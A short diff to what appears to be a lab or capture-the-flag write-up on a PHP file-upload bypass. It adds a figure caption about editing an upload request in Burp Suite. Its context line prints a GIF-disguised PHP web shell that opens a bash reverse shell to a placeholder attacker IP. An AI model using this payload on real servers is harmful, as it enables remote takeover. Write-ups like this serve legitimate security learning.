@@ -329,6 +329,7 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 ## 📸 Proof of Concept (PoC):
 ![PHP Upload Error](./PoC/Screenshot_25.png)
+*Figure X: Intercepting and modifying the file upload request to /assets/php/upload.php in Burp Suite Repeater with Cookie: isHuman=1 and a GIF magic header (GIF89a213213123), where uploading she_ll.php triggers a server-side validation error (ERROR: she_ll.php is not an image...).*
 
 
 
